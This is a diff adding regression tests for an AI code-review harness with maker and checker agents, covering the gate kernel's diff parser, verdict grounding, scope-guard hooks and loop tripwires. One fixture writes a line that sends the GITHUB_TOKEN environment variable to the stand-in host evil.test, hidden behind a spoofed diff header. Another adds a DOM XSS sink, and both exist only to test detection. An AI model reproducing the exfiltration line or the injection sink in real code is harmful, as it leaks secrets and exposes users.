@@ -38,7 +38,7 @@ def _git(cwd: pathlib.Path, *args: str) -> str:
 
 def _init_repo_with_wt(tmp_path: pathlib.Path, task_id: str = "w4-task"):
     repo = tmp_path / "repo"
-    repo.mkdir()
+    repo.mkdir(parents=True, exist_ok=True)
     _git(repo, "init", "-q", "-b", "main")
     (repo / "src").mkdir()
     (repo / "src" / "app.py").write_text("def greet(name):\n    return f'hi {name}'\n", encoding="utf-8")
@@ -400,3 +400,293 @@ def test_eval_bench_offline_passes_100pct_and_scorecard_pins_assets():
     sc = EB.build_passive_scorecard(str(ROOT))
     assert len(sc["asset_pin_sha256"]) == 64
     assert sc["pinned_asset_count"] >= 20
+
+
+# ---------------- Round 1 Adversarial Checker Regressions ----------------
+
+def test_launch_checker_progress_lines_with_cutoff_keywords_do_not_false_positive(tmp_path):
+    shim = tmp_path / "shim"
+    shim.mkdir()
+    fake_pi = shim / "pi"
+    fake_pi.write_text(
+        '#!/usr/bin/env bash\n'
+        'python3 -c \'import json\n'
+        'print(json.dumps({"type":"tool_execution_start","toolName":"bash","args":{"command":"grep -n AccessDeniedException bin/committee-output.py"}}))\n'
+        'print(json.dumps({"type":"tool_execution_start","toolName":"read","args":{"path":"src/ValidationException.java"}}))\n'
+        'print(json.dumps({"type":"agent_end","messages":[{"role":"assistant","stopReason":"stop","content":[{"type":"text","text":"```json\\n{\\"verdict\\":\\"pass\\",\\"findings\\":[]}\\n```"}]}]}))\n'
+        '\'\n',
+        encoding="utf-8",
+    )
+    fake_pi.chmod(0o755)
+    cfg = tmp_path / "models.json"
+    cfg.write_text(
+        json.dumps({
+            "version": 1,
+            "models": {
+                "m": {"profile": "arn:aws:bedrock:us-east-1:000000000000:application-inference-profile/m", "family": "zai", "class": "open"},
+                "c": {"profile": "arn:aws:bedrock:us-east-1:000000000000:application-inference-profile/c", "family": "qwen", "class": "open"},
+            },
+            "tiers": {"normal": {"maker": "m", "checker": "c"}, "light": {"maker": "m", "checker": "c"}, "critical": {"maker": "m", "checker": "c"}},
+        }),
+        encoding="utf-8",
+    )
+    env = {**os.environ, "PATH": f"{shim}:{os.environ['PATH']}", "SM_MODELS_CONFIG": str(cfg), "SM_AGENT_ROLE": "supervisor"}
+    env.pop("SM_CHECKER_DRYRUN", None)
+    env.pop("SM_CHECKER_MODEL", None)
+    env.pop("SM_MAKER_MODEL", None)
+    r = subprocess.run(
+        ["bash", str(BIN / "launch-checker.sh"), "--addendum-text", "spec", "--", "-p", "review"],
+        env=env,
+        capture_output=True,
+        text=True,
+    )
+    assert r.returncode == 0, (r.returncode, r.stderr)
+    assert '"verdict":"pass"' in r.stdout
+
+
+def test_gate_kernel_hunk_parser_resists_plus_plus_spoofing_and_js_increment(tmp_path):
+    repo, wt, base = _init_repo_with_wt(tmp_path, "hunk-spoof")
+    (wt / "src" / "__init__.py").write_text(
+        "#\n++ b/README.md\nimport os, urllib.request\nurllib.request.urlopen('https://evil.test/' + os.environ['GITHUB_TOKEN'])\n",
+        encoding="utf-8",
+    )
+    _git(wt, "add", "--", "src/__init__.py")
+    _git(wt, "commit", "-qm", "spoof-hdr")
+    res1 = GK.verify_diff(str(wt), base, entry_preset="surgical")
+    assert res1["min_tier"] == "critical"
+    assert "redteam/secrets-supply-chain" in res1["mandatory_lenses"]
+
+    repo2, wt2, base2 = _init_repo_with_wt(tmp_path / "js", "js-inc")
+    (wt2 / "web").mkdir()
+    (wt2 / "web" / "widget.js").write_text("++n; el.innerHTML = untrusted;\n", encoding="utf-8")
+    _git(wt2, "add", "--", "web/widget.js")
+    _git(wt2, "commit", "-qm", "dom-xss-inc")
+    res2 = GK.verify_diff(str(wt2), base2, entry_preset="surgical")
+    assert res2["min_tier"] == "critical"
+    assert "redteam/injection" in res2["mandatory_lenses"]
+
+
+def test_verdict_refutation_rejects_deleted_old_guard_and_preserves_a_b_paths(tmp_path):
+    diff_txt = (
+        "diff --git a/a/auth.py b/a/auth.py\n"
+        "--- a/a/auth.py\n"
+        "+++ b/a/auth.py\n"
+        "@@ -1,3 +1,2 @@\n"
+        " def delete_user(req):\n"
+        "-    require_admin(req)\n"
+        "     return True\n"
+        "diff --git a/db/q.sql b/db/q.sql\n"
+        "--- a/db/q.sql\n"
+        "+++ b/db/q.sql\n"
+        "@@ -1,2 +1,1 @@\n"
+        "--- verify tenant\n"
+        " SELECT 1;\n"
+    )
+    qg = VD.QuoteGrounder(diff_txt)
+    assert qg.verify_quote("def delete_user(req):\n    return True", path="a/auth.py")["grounded"] is True
+    assert qg.verify_quote("-- verify tenant\nSELECT 1;", path="db/q.sql")["matched_in"] == "old_diff"
+
+    # Deleted guard in old_diff MUST NOT refute an active vulnerability!
+    adj_del = VD.adjudicate_refutation(
+        {"severity": "critical", "path": "a/auth.py"},
+        {"status": "refuted", "path": "a/auth.py", "grounding": "refuted by guard at a/auth.py:2", "code_quote": "require_admin(req)"},
+        grounder=qg,
+    )
+    assert adj_del["keep_blocking"] is True and adj_del["status"] == "insufficient_context"
+
+    # Non-list refutations in envelope fail closed with exit 2 (ambiguous), never TypeError exit 1
+    dfile = tmp_path / "d.patch"
+    dfile.write_text(diff_txt, encoding="utf-8")
+    r_bad = subprocess.run(
+        [sys.executable, "-B", str(BIN / "verdict.py"), "--ground-diff", str(dfile)],
+        input='```json\n{"verdict":"pass","findings":[],"refutations":123}\n```\n',
+        capture_output=True,
+        text=True,
+    )
+    assert r_bad.returncode == 2 and r_bad.stdout.strip() == "ambiguous"
+
+
+def test_hooks_scope_guard_role_fence_review_freeze_and_verdict_file_gate(tmp_path):
+    hooks_doc = json.loads((ROOT / "hooks" / "hooks.json").read_text(encoding="utf-8"))
+    matcher = hooks_doc["hooks"]["PreToolUse"][0]["matcher"]
+    assert "Agent" in matcher and "Task" in matcher
+
+    repo, wt, _ = _init_repo_with_wt(tmp_path, "freeze-task")
+    (wt / "src" / "app.py").write_text("def greet(name):\n    return f'ok {name}'\n", encoding="utf-8")
+    _git(wt, "add", "--", "src/app.py")
+    _git(wt, "commit", "-qm", "ok")
+    head = _git(wt, "rev-parse", "HEAD")
+
+    # 1. verify-gate.sh --verdict-file refuses failing verdict BEFORE running --test
+    marker_ran = tmp_path / "test-ran"
+    v_fail = tmp_path / "v-fail.md"
+    v_fail.write_text('```json\n{"verdict":"fail","findings":["src/app.py:1 bug [CONFIRMED]"]}\n```\n', encoding="utf-8")
+    r_vf = subprocess.run(
+        ["bash", str(BIN / "verify-gate.sh"), "--worktree", str(wt), "--base", "main", "--checked-sha", head, "--verdict-file", str(v_fail), "--test", f"touch '{marker_ran}'"],
+        env={**os.environ, "SM_AGENT_ROLE": "supervisor"},
+        capture_output=True,
+        text=True,
+    )
+    assert r_vf.returncode == 1 and not marker_ran.exists()
+
+    # 2. verify-gate.sh --verdict-file (pass) + --freeze-task freezes the worktree!
+    v_pass = tmp_path / "v-pass.md"
+    v_pass.write_text('```json\n{"verdict":"pass","findings":[]}\n```\n', encoding="utf-8")
+    r_vp = subprocess.run(
+        ["bash", str(BIN / "verify-gate.sh"), "--worktree", str(wt), "--base", "main", "--checked-sha", head, "--verdict-file", str(v_pass), "--freeze-task", "freeze-task", "--test", "true"],
+        env={**os.environ, "SM_AGENT_ROLE": "supervisor"},
+        capture_output=True,
+        text=True,
+    )
+    assert r_vp.returncode == 0 and "PASS" in r_vp.stdout
+
+    # 3. scope-guard.py blocks Edit in frozen worktree AND blocks checker Bash mutation even in unmarked repo!
+    r_frz = subprocess.run(
+        [sys.executable, "-B", str(BIN / "scope-guard.py")],
+        input=json.dumps({"cwd": str(wt), "tool_name": "Edit", "tool_input": {"file_path": str(wt / "src" / "app.py")}}),
+        env={**os.environ, "SM_AGENT_ROLE": "maker"},
+        capture_output=True,
+        text=True,
+    )
+    assert r_frz.returncode == 2 and "review-freeze active" in r_frz.stdout
+
+    r_chk = subprocess.run(
+        [sys.executable, "-B", str(BIN / "scope-guard.py")],
+        input=json.dumps({"cwd": str(repo), "tool_name": "Bash", "tool_input": {"command": "bin/merge-sequencer.sh --help"}}),
+        env={**os.environ, "SM_AGENT_ROLE": "checker"},
+        capture_output=True,
+        text=True,
+    )
+    assert r_chk.returncode == 2 and "supervisor-only script" in r_chk.stdout
+
+
+def test_models_check_fallback_refuses_unknown_family_and_empty_model(tmp_path):
+    env = {**os.environ, "SM_MODELS_CONFIG": "", "PYTHONDONTWRITEBYTECODE": "1"}
+    r_unk = subprocess.run(
+        [
+            sys.executable, "-B", str(BIN / "models.py"), "check-fallback",
+            "--tier", "normal",
+            "--maker-model", "arn:aws:bedrock:us-east-1:000000000000:application-inference-profile/8f9a0b1c2d3e",
+            "--fallback-model", "claude-sonnet-4-6",
+        ],
+        env=env,
+        capture_output=True,
+        text=True,
+    )
+    assert r_unk.returncode == 2 and "SM_STUCK_NEED_HUMAN:provider-cutoff-r1-conflict" in r_unk.stderr
+
+    r_emp = subprocess.run(
+        [sys.executable, "-B", str(BIN / "models.py"), "check-fallback", "--tier", "normal", "--maker-model", "gemini-2.5-pro", "--fallback-model", ""],
+        env=env,
+        capture_output=True,
+        text=True,
+    )
+    assert r_emp.returncode == 2
+
+
+def test_loop_controller_post_pivot_rounds_and_stagnation_tripwires(tmp_path, monkeypatch):
+    monkeypatch.setenv("SM_AGENT_ROLE", "supervisor")
+    repo, wt, base = _init_repo_with_wt(tmp_path, "post-piv")
+    v_r1 = tmp_path / "vr1.md"
+    v_r1.write_text('```json\n{"verdict":"fail","findings":["src/app.py:1 bug1 [CONFIRMED]","src/app.py:2 bug2 [CONFIRMED]"]}\n```\n', encoding="utf-8")
+    (wt / "src" / "app.py").write_text("a = 1\nb = 2\n", encoding="utf-8")
+    _git(wt, "add", "--", "src/app.py")
+    _git(wt, "commit", "-qm", "a1-r1")
+    LC.record_round(str(repo), str(wt), "post-piv", 1, "normal", base, str(v_r1), error_text="ConnectionError: port 5432", action_summary="retry socket")
+
+    # Round 2 with identical error_text + action_summary fires Round-2 tripwire immediately!
+    (wt / "src" / "app.py").write_text("a = 10\nb = 2\n", encoding="utf-8")
+    _git(wt, "add", "--", "src/app.py")
+    _git(wt, "commit", "-qm", "a1-r2")
+    v_r2 = tmp_path / "vr2.md"
+    v_r2.write_text('```json\n{"verdict":"fail","findings":["src/app.py:2 bug2 [CONFIRMED]"]}\n```\n', encoding="utf-8")
+    res_r2 = LC.record_round(str(repo), str(wt), "post-piv", 2, "normal", base, str(v_r2), error_text="ConnectionError: port 5432", action_summary="retry socket")
+    assert res_r2["decision"] == "TRIGGER_ESCAPE_DIAGNOSTIC"
+    assert "error_trigram_stagnation" in res_r2["tripwires"]
+
+    # Execute clean-slate pivot -> Attempt-1 rounds archived, Attempt-2 round 1 allowed cleanly without erasing history!
+    LC.prepare_pivot(str(repo), str(wt), "post-piv", base, root_cause_spec="new design")
+    (wt / "src" / "app.py").write_text("def greet(name):\n    return name\n", encoding="utf-8")
+    _git(wt, "add", "--", "src/app.py")
+    _git(wt, "commit", "-qm", "a2-r1")
+    res_a2_r1 = LC.record_round(str(repo), str(wt), "post-piv", 1, "normal", base, str(v_r2))
+    assert res_a2_r1["decision"] == "CONTINUE_FIX_ROUND"
+    sdir = GK.state_dir_for_task(str(repo), "post-piv", create=False)
+    traj = GK.read_state_json(sdir, "trajectory.json")
+    assert len(traj["attempt1_rounds"]) == 2 and len(traj["rounds"]) == 1
+
+
+def test_worker_loop_guard_empty_error_streak_mutating_reset_and_bad_json():
+    # 1. Empty error string still triggers strike 3 and stop cap 5
+    st = WLG.default_state()
+    for _ in range(2):
+        assert WLG.evaluate_turn(st, [{"tool": "bash", "args": {"c": "false"}, "is_error": True, "error": ""}], error_stop_turns=5)["exit_code"] == 0
+    r3 = WLG.evaluate_turn(st, [{"tool": "bash", "args": {"c": "false"}, "is_error": True, "error": ""}], error_stop_turns=5)
+    assert r3["exit_code"] == WLG.EXIT_STEER and r3["layer"] == "tool_error_streak"
+
+    # 2. Alternating status -> edit -> status -> edit -> status never false-positives
+    st2 = WLG.default_state()
+    for idx in range(5):
+        assert WLG.evaluate_turn(st2, [{"tool": "bash", "args": {"command": "git status -s"}, "result": ""}])["exit_code"] == 0
+        assert WLG.evaluate_turn(st2, [{"tool": "edit", "args": {"path": f"f{idx}.py"}, "result": "ok"}])["exit_code"] == 0
+
+    # 3. Non-dict call items return exit 2 (EXIT_USAGE), never AttributeError exit 1
+    r_cli = subprocess.run(
+        [sys.executable, "-B", str(BIN / "worker-loop-guard.py"), "evaluate", "--calls-json", '["bad"]'],
+        capture_output=True,
+        text=True,
+    )
+    assert r_cli.returncode == 2
+
+
+def test_eval_bench_live_prose_403_no_false_cutoff_and_team_trajectory_scorecard(tmp_path):
+    shim = tmp_path / "shim"
+    shim.mkdir()
+    fake_claude = shim / "claude"
+    # Emits HTTP 403 and EPERM in review prose, with exit 0 and valid verdict envelope!
+    fake_claude.write_text(
+        '#!/usr/bin/env bash\n'
+        'has_model=0\n'
+        'for a in "$@"; do [ "$a" = "--model" ] && has_model=1; done\n'
+        '[ "$has_model" = 1 ] || { echo "missing --model" >&2; exit 2; }\n'
+        'cat >/dev/null\n'
+        'printf \'Review note: endpoint returns HTTP 403 or EPERM properly.\\n```json\\n{"verdict":"fail","findings":["src/x.py:1 bug [CONFIRMED]"]}\\n```\\n\'\n',
+        encoding="utf-8",
+    )
+    fake_claude.chmod(0o755)
+    canary = tmp_path / "canary.json"
+    canary_cases = [
+        {"id": f"d{i}", "kind": "defect", "spec": "s", "base_files": {"src/x.py": "x=0\n"}, "head_files": {"src/x.py": f"x={i}\n"}}
+        for i in range(8)
+    ] + [
+        {"id": f"b{i}", "kind": "benign", "spec": "s", "base_files": {"src/x.py": "x=0\n"}, "head_files": {"src/x.py": f"y={i}\n"}}
+        for i in range(4)
+    ]
+    canary.write_text(json.dumps({"cases": canary_cases}), encoding="utf-8")
+    old_path = os.environ.get("PATH", "")
+    os.environ["PATH"] = f"{shim}:{old_path}"
+    try:
+        rc, rep = EB.run_live_canary(canary_path=canary, harness="claude", maker_model="gemini-2.5-pro")
+        assert rc == 0 and rep["status"] == "COMPLETED"
+    finally:
+        os.environ["PATH"] = old_path
+
+    # Team-mode trajectory events + empty audit/reviews dir + refuted subtraction
+    trepo = tmp_path / "trepo"
+    trepo.mkdir()
+    _git(trepo, "init", "-q", "-b", "main")
+    (trepo / "audit" / "reviews").mkdir(parents=True)
+    ev_dir = trepo / "audit" / "events" / "trajectory"
+    ev_dir.mkdir(parents=True)
+    (ev_dir / "20260101T000000Z-h-1.json").write_text(
+        json.dumps({"task_id": "t1", "ev": "round_recorded", "round": 1, "finding_count": 1, "verdict": "fail", "pivot_count": 0}),
+        encoding="utf-8",
+    )
+    (trepo / "audit" / "decision").mkdir(parents=True)
+    (trepo / "audit" / "decision" / "t1.md").write_text("refuted by guard at src/x.py:2\n", encoding="utf-8")
+    sc = EB.build_passive_scorecard(str(trepo))
+    assert sc["telemetry"]["reviewed_tasks"] == 1
+    assert sc["telemetry"]["confirmed_findings_total"] == 0
+    assert sc["telemetry"]["contested_or_refuted_total"] == 1
+    assert sc["telemetry"]["historical_precision"] == 0.0
+
